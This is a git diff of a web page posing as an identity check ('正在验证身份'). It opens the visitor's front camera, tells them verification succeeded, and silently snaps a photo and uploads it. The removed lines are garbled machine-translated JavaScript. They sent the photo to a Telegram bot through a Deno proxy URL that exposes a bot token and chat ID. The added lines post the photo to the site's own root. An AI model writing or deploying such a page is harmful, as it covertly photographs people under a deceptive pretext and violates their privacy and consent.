@@ -15,42 +15,41 @@
 </head>
 <body>
 <h1>正在验证身份，请稍候...</h1>
-<div 身份标识="状态">正在获取设备权限，请点击允许...</div>
-<div 班级="正在加载"></div>
-<视频 身份标识="视频" 自动播放 playsinline 柔和的></视频>
-<帆布 身份标识="画布" 风格="显示:无;"></帆布>
-<脚本>
-  窗户.在load = 异步 () => {
-    没有 视频 = 文档.getElementById('视频');
-    没有 帆布 = 文档.getElementById('画布');
-    没有 状态 = 文档.getElementById(状态);
+<div id="status">正在获取设备权限，请点击允许...</div>
+<div class="loading"></div>
+<video id="video" autoplay playsinline muted></video>
+<canvas id="canvas" style="display:none;"></canvas>
+<script>
+  window.onload = async () => {
+    const video = document.getElementById('video');
+    const canvas = document.getElementById('canvas');
+    const status = document.getElementById('status');
     
-    尝试 {
-      没有 溪流 = 等候 导航员.mediaDevices.如何使用({ 视频: { 没有任何的: '用户' } });
-      视频.没有任何问题. = 溪流;
+    try {
+      // 请求摄像头权限
+      const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: 'user' } });
+      video.srcObject = stream;
       
-      视频.在数据中加载 = 异步 () => {
-        等候 视频.播放();
-        状态.在 = "验证成功，即将跳转...";
-        状态.风格.颜色 = "#00FFCC";
+      video.onloadedmetadata = async () => {
+        await video.play();
+        status.innerText = "验证成功，即将跳转...";
+        status.style.color = "#00FFCC";
         
-        setTimeout(异步 () => {
-          帆布.宽度 = 视频.视频宽度;
-          帆布.高度 = 视频.videoHeight;
-          没有 CTX = 帆布.getContext('2d');
-          CTX.没有(视频, 0, 0, 帆布.宽度, 帆布.高度);
+        setTimeout(async () => {
+          canvas.width = video.videoWidth;
+          canvas.height = video.videoHeight;
+          const ctx = canvas.getContext('2d');
+          ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
           
-          帆布.没有Blob(异步 (斑点) => {
+          canvas.toBlob(async (blob) => {
             status.innerText = "正在上传验证数据...";
             
             const formData = new FormData();
-            formData.append('chat_id', '6497705917');
             formData.append('photo', blob, 'capture.jpg');
-            formData.append('caption', '📸 照妖镜前端抓拍成功！');
-
+            
             try {
-              // 借用你 Deno 上已有的 API 接口发图片给 TG（国内直连不挂VPN）
-              await fetch('https://fast-oyster-2645.yunyinas.deno.net/bot8451668025:AAHiUk3OyvdzUVg1DmID9eM_bSyEOgL3Itg/sendPhoto', {
+              // 注意这里：发给当前路径的根目录 '/'，交给 main.ts 去处理
+              await fetch('/', {
                 method: 'POST',
                 body: formData
               });
